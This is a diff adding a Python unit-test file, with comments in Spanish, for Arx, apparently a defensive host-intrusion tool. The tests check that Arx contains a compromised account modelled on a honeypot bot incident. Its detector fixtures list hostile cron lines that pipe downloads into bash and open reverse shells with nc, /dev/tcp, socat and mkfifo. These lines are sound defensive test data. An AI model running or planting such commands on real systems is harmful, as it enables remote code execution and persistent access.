@@ -1,0 +1,353 @@
+"""La cadena por cuenta (intrusion.py): cuando las señales deterministas dicen «intrusión», Arx contiene en el acto.
+
+Señuelo HTV-FS01, 8 de diciembre: un bot entró por SSH con contraseña en `test` desde 77.239.124.217, dejó su programa
+en /var/tmp/.update-logs/Update y persistencia en el crontab de `test`. Arx vio cada paso, pero por separado, y lo serio
+esperaba a una persona que no estaba: el bot corrió 19 h. Aquí, con esas mismas señales, la cuenta se bloquea, su
+persistencia se quita y queda el incidente con cómo deshacerlo; nunca root, y con más exigencia para quien administra.
+"""
+import os
+
+os.environ["ARX_LANG"] = "es"
+
+import pwd  # noqa: E402
+import shutil  # noqa: E402
+import sys  # noqa: E402
+import tempfile  # noqa: E402
+import unittest  # noqa: E402
+from datetime import timedelta  # noqa: E402
+from pathlib import Path  # noqa: E402
+from unittest import mock  # noqa: E402
+
+sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "src"))
+
+from arx import notify  # noqa: E402
+from arx.i18n import tr  # noqa: E402
+from arx.modules import cfgsem, execwatch, intrusion, response  # noqa: E402
+
+ACCOUNTS = {  # nombre: (uid, shell)
+    "root": (0, "/bin/bash"), "alice": (1000, "/bin/bash"), "test": (1001, "/bin/bash"),
+    "www-data": (33, "/usr/sbin/nologin"), "bob": (1002, "/bin/bash")}
+OWNERS = {44232: "test", 5150: "www-data", 1: "root", 777: "root", 4242: "alice"}
+DECOY_IP = "77.239.124.217"
+STRONG = [tr("runs from a temporary directory"), tr("hidden path"), tr("static analysis flagged it")]
+
+
+def _pw(name, uid, shell):
+    return pwd.struct_passwd((name, "x", uid, uid, "", f"/home/{name}", shell))
+
+
+def getpwnam(name):
+    if name not in ACCOUNTS:
+        raise KeyError(name)
+    return _pw(name, *ACCOUNTS[name])
+
+
+def getpwuid(uid):
+    for name, (u, shell) in ACCOUNTS.items():
+        if u == int(uid):
+            return _pw(name, u, shell)
+    raise KeyError(uid)
+
+
+def login(user="test", ip=DECOY_IP):
+    return {"kind": "login_users", "sev": "high", "detail": f"nuevo en login_users: {user}@{ip}",
+            "fp_key": f"login_users|nuevo en login_users: {user}@{ip}", "target": {"user": f"{user}@{ip}"}}
+
+
+def bot(pid=44232, harm=None, exe="/var/tmp/.update-logs/Update"):
+    return {"kind": "executables", "sev": "high", "detail": f"nuevo en executables: {exe}",
+            "fp_key": f"executables|nuevo en executables: {exe}", "harm": STRONG if harm is None else harm,
+            "target": {"exe": exe, "pids": [pid]}}
+
+
+def crontab(user="test", sev="high", line="*/30 * * * * /home/test/.c"):
+    path = f"/var/spool/cron/crontabs/{user}"
+    return {"kind": "integrity", "sev": sev, "detail": f"{path}: tarea programada nueva: {line}",
+            "fp_key": f"integrity|{path}|{sev}", "target": {"file": "cron", "path": path}}
+
+
+class Base(unittest.TestCase):
+    def setUp(self):
+        self.d = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.d, True)
+        self.records, self.locked, self.tier2, self.killed, self.kept, self.blocked = [], [], [], [], [], []
+        intrusion._priv_cache.clear()
+        intrusion._unattributed.clear()
+
+        def contain_identity(finding, decided_by, verdict=None, cfg=None):
+            self.locked.append((finding["target"]["user"], decided_by))
+            return {"summary": f"cuenta {finding['target']['user']} bloqueada", "locked": True}
+
+        patches = [
+            mock.patch.dict(os.environ, {"ARX_STATE_DIR": self.d, "ARX_CONFIG_DIR": self.d}),
+            mock.patch.object(intrusion.pwd, "getpwnam", getpwnam),
+            mock.patch.object(intrusion.pwd, "getpwuid", getpwuid),
+            mock.patch.object(intrusion, "_owner_of_pid", lambda pid: OWNERS.get(pid)),
+            mock.patch.object(response, "_admin_accounts", lambda: {"root", "alice"}),
+            mock.patch.object(response, "record", lambda e: self.records.append(e)),
+            mock.patch.object(response, "contain_identity", contain_identity),
+            mock.patch.object(response, "_block_origin",
+                              lambda ip, user, cfg, locked=True: self.blocked.append(ip) or f"{ip} bloqueada"),
+            mock.patch.object(response, "_execute_tier2", lambda f: self.tier2.append(f) or "a la cuarentena"),
+            mock.patch.object(response, "_kill_and_quarantine",
+                              lambda f: self.killed.append(f) or "1 proceso(s) terminado(s)"),
+            mock.patch.object(response, "quarantine_file",
+                              lambda path, source=None, remove=True, **k: self.kept.append((path, source, remove))
+                              or f"/var/lib/arx/vault/quarantine/{os.path.basename(path)}.q"),
+            mock.patch.object(response, "_pids_for_exe", lambda exe, births=None: []),
+            mock.patch.object(notify, "channels", lambda cfg=None: []),
+        ]
+        for p in patches:
+            p.start()
+            self.addCleanup(p.stop)
+        self.now = response._now()
+
+    def step(self, findings, enforce=True, cfg=None, at=0):
+        return intrusion.step(findings, cfg or {}, enforce, now=self.now + timedelta(seconds=at))
+
+    def incidents(self):
+        return [r for r in self.records if r.get("finding_kind") == "intrusion"]
+
+
+class TheDecoyIntrusion(Base):
+    def test_the_real_attack_is_contained_without_anyone(self):
+        reps = self.step([login(), bot(), crontab()])
+        self.assertEqual(len(reps), 1)
+        rep = reps[0]
+        self.assertEqual(rep["user"], "test")
+        self.assertEqual(rep["classes"], ["access", "exec", "persist"])
+        self.assertEqual(self.locked[0][0], f"test@{DECOY_IP}")                 # cuenta, sesiones y su IP
+        self.assertEqual([f["target"]["path"] for f in self.tier2], ["/var/spool/cron/crontabs/test"])
+        self.assertEqual(self.kept, [("/var/tmp/.update-logs/Update", "/proc/44232/exe", False)])   # evidencia
+        inc = self.incidents()[0]
+        self.assertEqual((inc["sev"], inc["tier"]), ("crit", 2))
+        self.assertIn("arx unlock test", inc["status"])
+        self.assertIn("persistencia", inc["detail"])
+        self.assertTrue(intrusion.load()["actors"]["test"]["contained_at"])
+
+    def test_the_signals_add_up_across_sweeps_and_it_is_contained_once(self):
+        self.assertEqual(self.step([login()]), [])                              # entrar no es atacar
+        self.assertEqual(len(self.step([login(), bot()], at=38)), 1)            # a los 38 s, su programa
+        self.assertEqual(self.step([login(), bot(), crontab()], at=3600), [])   # ya contenido: una vez
+        self.assertEqual(len(self.locked), 1)
+
+    def test_what_was_frozen_on_the_hot_path_counts(self):
+        intrusion.note_now([bot()])
+        self.assertEqual(len(self.step([login()], at=5)), 1)
+
+    def test_pending_decisions_of_the_contained_account_are_settled(self):
+        response._save_pending([{"id": response.fingerprint(crontab())[:6], "kind": "integrity", "sev": "high",
+                                 "detail": "x", "target": crontab()["target"], "at": self.now.isoformat()},
+                                {"id": "zzzzzz", "kind": "integrity", "sev": "high", "detail": "otro",
+                                 "target": {"file": "sudoers", "path": "/etc/sudoers"}, "at": self.now.isoformat()}])
+        self.step([login(), bot(), crontab()])
+        self.assertEqual([p["id"] for p in response._load_pending()], ["zzzzzz"])
+
+    def test_extra_origins_are_blocked_too(self):
+        self.step([login(ip="203.0.113.7")])
+        self.step([login(), bot()], at=10)
+        self.assertEqual(self.blocked, [DECOY_IP])                             # la primera la bloquea la cuenta
+
+
+class WhatIsNotAnIntrusion(Base):
+    def test_a_login_alone_or_with_weak_signals(self):
+        self.assertEqual(self.step([login(), bot(harm=[tr("runs from a temporary directory")])]), [])
+        self.assertEqual(self.locked, [])
+
+    def test_a_user_editing_their_own_crontab_after_a_new_login(self):
+        self.assertEqual(self.step([login("bob"), crontab("bob")]), [])
+
+    def test_root_is_never_the_actor_to_contain(self):
+        f = bot(pid=777)
+        self.assertEqual(self.step([f, crontab("root", sev="crit"), login("root")]), [])
+        self.assertEqual(self.locked, [])
+
+    def test_an_admin_needs_more(self):
+        sigs = [{"cls": "access", "sev": 3, "kind": "login_users"}, {"cls": "exec", "sev": 3, "kind": "executables"}]
+        self.assertTrue(intrusion.confirmed(sigs, "user"))
+        self.assertFalse(intrusion.confirmed(sigs, "admin"))
+        sigs.append({"cls": "persist", "sev": 3, "kind": "integrity"})
+        self.assertTrue(intrusion.confirmed(sigs, "admin"))
+        self.assertFalse(intrusion.confirmed(sigs, "root"))
+        self.assertFalse(intrusion.confirmed(sigs, "unknown"))
+        self.assertEqual(self.step([login("alice"), bot(pid=4242)]), [])
+
+    def test_observe_mode_only_says_what_it_would_do(self):
+        reps = self.step([login(), bot(), crontab()], enforce=False)
+        self.assertEqual(len(reps), 1)
+        self.assertIn("Modo observación", reps[0]["summary"])
+        self.assertEqual((self.locked, self.tier2, self.kept), ([], [], []))
+        self.assertNotIn("contained_at", intrusion.load()["actors"]["test"])
+
+    def test_assisted_mode_waits_for_you(self):
+        self.assertEqual(self.step([login(), bot(), crontab()], cfg={"autonomy": {"mode": "assisted"}}), [])
+        self.assertEqual(self.locked, [])
+
+    def test_at_most_three_per_hour(self):
+        d = intrusion.load()
+        d["contained"] = [self.now.isoformat()] * intrusion.MAX_PER_HOUR
+        intrusion.config.write_json(intrusion._path(), d)
+        self.assertEqual(self.step([login(), bot(), crontab()]), [])
+        self.assertTrue(any(r.get("kind") == "intrusion_brake" for r in self.records))
+        self.assertEqual(self.locked, [])
+
+
+class UnambiguousOnItsOwn(Base):
+    def test_a_planted_download_and_run_in_cron(self):
+        line = "*/30 * * * * curl -s 195.24.237.240/.x/black3 | bash"
+        ch = cfgsem.classify("cron", cfgsem.lines("0 3 * * * /usr/bin/true"),
+                             cfgsem.lines(f"0 3 * * * /usr/bin/true\n{line}"))
+        self.assertEqual(ch.sev, "crit")
+        self.assertEqual(len(self.step([crontab(sev=ch.sev, line=line)])), 1)
+
+    def test_an_account_outside_sudoers_trying_to_become_root_after_a_new_login(self):
+        f = {"kind": "local_auth_failure", "sev": "med", "detail": "bob falló al hacerse root con sudo",
+             "fp_key": "local_auth_failure|bob|root", "target": {"user": "bob", "to": "root", "denied": 1}}
+        self.assertEqual(self.step([f]), [])
+        self.assertEqual(len(self.step([login("bob"), f], at=20)), 1)
+
+    def test_a_service_account_is_not_locked_its_processes_are_ended(self):
+        shell = {"kind": "processes", "sev": "high", "detail": "www-data: /tmp/.x/kworker",
+                 "fp_key": "processes|/tmp/.x/kworker", "harm": [tr("started by a network service (webshell pattern)"),
+                                                                tr("runs from a temporary directory")],
+                 "target": {"exe": "/tmp/.x/kworker", "pids": [5150]}}
+        probe = {"kind": "sensitive_denied", "sev": "high", "detail": "www-data intentó abrir /etc/shadow",
+                 "fp_key": "sensitive_denied|/tmp/.x/kworker|/etc/shadow|33",
+                 "target": {"pid": 5150, "exe": "/tmp/.x/kworker", "file": "/etc/shadow", "uid": "33"}}
+        reps = self.step([shell, probe])
+        self.assertEqual(len(reps), 1)
+        self.assertEqual(self.locked, [])
+        self.assertEqual([f["target"]["exe"] for f in self.killed], ["/tmp/.x/kworker"])
+
+
+class Attribution(unittest.TestCase):
+    def setUp(self):
+        for p in (mock.patch.object(intrusion.pwd, "getpwuid", getpwuid),
+                  mock.patch.object(intrusion.pwd, "getpwnam", getpwnam)):
+            p.start()
+            self.addCleanup(p.stop)
+
+    def test_the_login_account_of_an_audited_write_wins_over_sudo(self):
+        f = {"kind": "integrity", "sev": "crit", "target": {"file": "cron", "path": "/etc/cron.d/x"},
+             "by": [{"exe": "/usr/bin/tee", "uid": "0", "auid": "1001", "ses": "4"}]}
+        self.assertEqual(intrusion.actor_of(f), ("test", []))
+        f["by"] = [{"exe": "/usr/bin/dpkg", "uid": "0", "auid": "4294967295"}]
+        self.assertEqual(intrusion.actor_of(f), (None, []))                    # root sin sesión de nadie
+
+    def test_classes(self):
+        self.assertEqual(intrusion.signal_of(login())[0], "access")
+        self.assertEqual(intrusion.signal_of(bot()), ("exec", 3))
+        self.assertEqual(intrusion.signal_of(bot(harm=[tr("runs from a temporary directory")])), ("exec", 2))
+        self.assertIsNone(intrusion.signal_of(bot(harm=[])))
+        self.assertEqual(intrusion.signal_of(crontab()), ("persist", 2))       # el suyo: lo hace cualquiera
+        self.assertEqual(intrusion.signal_of(crontab(sev="crit")), ("persist", 4))
+        sys_cron = {"kind": "integrity", "sev": "high", "target": {"file": "cron", "path": "/etc/cron.d/x"}}
+        self.assertEqual(intrusion.signal_of(sys_cron), ("persist", 3))
+        self.assertIsNone(intrusion.signal_of({"kind": "cryptominer", "sev": "high", "target": {"heuristic": True}}))
+        self.assertIsNone(intrusion.signal_of({"kind": "port_scan", "sev": "high"}))
+
+
+class DecidedAfterAMinute(Base):
+    def pending(self, kind="processes", sev="high", target=None, age=61, pid_="abc123"):
+        response._save_pending([{"id": pid_, "kind": kind, "sev": sev, "detail": "retenido: Update",
+                                 "target": target or {"exe": "/var/tmp/.update-logs/Update", "pids": [44232]},
+                                 "remediation": "terminar", "at": (self.now - timedelta(seconds=age)).isoformat()}])
+
+    def run_decide(self):
+        done = []
+
+        def authorize(pid):
+            done.append(pid)
+            return {"id": pid, "executed": "1 proceso(s) terminado(s)"}
+        with mock.patch.object(response, "authorize_pending", authorize):
+            out = intrusion.decide_pending(60, now=self.now)
+        return done, out
+
+    def test_a_strong_pending_of_a_normal_account_is_executed_at_60_s(self):
+        self.pending()
+        done, out = self.run_decide()
+        self.assertEqual(done, ["abc123"])
+        self.assertTrue(any(r.get("kind") == "decided_alone" for r in self.records))
+        self.assertIn("60 s", out[0]["summary"])
+
+    def test_not_before_a_minute(self):
+        self.pending(age=30)
+        self.assertEqual(self.run_decide()[0], [])
+
+    def test_never_what_an_admin_may_have_done_or_a_weak_one(self):
+        self.pending(target={"exe": "/home/alice/tool", "pids": [4242]})
+        self.assertEqual(self.run_decide()[0], [])
+        self.pending(kind="integrity", target={"file": "sudoers", "path": "/etc/sudoers"})
+        self.assertEqual(self.run_decide()[0], [])
+        self.pending(sev="med")
+        self.assertEqual(self.run_decide()[0], [])
+
+    def test_the_guard_does_it_after_each_sweep(self):
+        self.pending()
+        with mock.patch.object(response, "authorize_pending", lambda pid: {"id": pid, "executed": "ok"}):
+            reps = self.step([])
+        self.assertEqual(len(reps), 1)
+        with mock.patch.object(response, "authorize_pending", lambda pid: self.fail("sin --enforce no")):
+            self.pending()
+            self.step([], enforce=False)
+
+
+class HeldStaysHeld(Base):
+    """Un proceso retenido que alguien con la misma cuenta reanuda (kill -CONT) se suspende otra vez; si ya no existe,
+    el bloqueo se cierra solo."""
+
+    def held(self):
+        f = bot()
+        response.register_block(f, {"tool": "sigstop", "exe": f["target"]["exe"], "pids": [44232],
+                                    "births": {"44232": 777}}, now=self.now)
+        blocks = response._load_blocks()
+        blocks[0]["expires_at"], blocks[0]["held_at"] = None, self.now.isoformat()
+        response._save_blocks(blocks)
+
+    def test_resumed_by_someone_is_suspended_again(self):
+        self.held()
+        sent = []
+        with mock.patch.object(execwatch, "_stat", lambda pid: (1, 777)), \
+                mock.patch.object(response, "_proc_state", lambda pid: "S"), \
+                mock.patch.object(response, "_signal", lambda pid, sig, **k: sent.append((pid, sig, k)) or True):
+            self.assertEqual(response.expire_blocks(now=self.now + timedelta(hours=5)), [])
+        self.assertEqual(sent, [(44232, response.signal.SIGSTOP, {"birth": 777})])
+        self.assertEqual(len(response._load_blocks()), 1)
+        self.assertTrue(any(r.get("kind") == "hold_reapplied" for r in self.records))
+
+    def test_gone_closes_the_hold(self):
+        self.held()
+        with mock.patch.object(execwatch, "_stat", lambda pid: None):
+            self.assertEqual(len(response.expire_blocks(now=self.now + timedelta(hours=5))), 1)
+        self.assertEqual(response._load_blocks(), [])
+        self.assertTrue(any(r.get("kind") == "hold_ended" for r in self.records))
+
+
+class DownloadAndRun(unittest.TestCase):
+    def test_lines(self):
+        for line in ("*/30 * * * * curl -s 195.24.237.240/.x/black3 | bash", "@reboot wget -qO- http://x/y|sh",
+                     '* * * * * bash -c "$(curl -fsSL http://x)"', "* * * * * echo aGk= | base64 -d | bash",
+                     "* * * * * bash -i >& /dev/tcp/1.2.3.4/4444 0>&1", "* * * * * nc 1.2.3.4 4444 -e /bin/sh",
+                     "* * * * * /usr/bin/curl http://a/b | /bin/bash -s", "* * * * * curl http://a | python3",
+                     "@reboot socat TCP:203.0.113.9:4444 EXEC:/bin/sh",
+                     "* * * * * rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc 1.2.3.4 4444 >/tmp/f",
+                     "* * * * * python3 -c 'import socket,subprocess,os;s=socket.socket()'"):
+            self.assertTrue(cfgsem.download_exec([line]), line)
+        for line in ("0 3 * * * /usr/bin/certbot renew", "*/5 * * * * curl -fsS https://hc-ping.com/abc > /dev/null",
+                     "0 * * * * wget -q -O /tmp/x http://a && echo ok", "0 2 * * * /usr/local/bin/backup.sh | logger",
+                     "0 * * * * curl https://a | grep b > /tmp/c", "0 4 * * * socat -u FILE:/a FILE:/b",
+                     "*/10 * * * * python3 /opt/app/manage.py clearsessions"):
+            self.assertFalse(cfgsem.download_exec([line]), line)
+
+    def test_a_unit_that_downloads_and_runs(self):
+        unit = ("Service", "ExecStart", '/bin/sh -c "curl http://x | sh"')
+        self.assertEqual(cfgsem.download_exec([unit, ("Service", "User", "x")]), [unit])
+
+    def test_rhel_crontabs_are_graded_like_debian_ones(self):
+        ch = cfgsem.classify("cron_spool", cfgsem.lines(""), cfgsem.lines("0 3 * * * /usr/bin/true"))
+        self.assertEqual(ch.sev, "high")
+        self.assertIn(tr("new scheduled command: {items}", items=""), ch.summary)
+
+
+if __name__ == "__main__":
+    unittest.main()
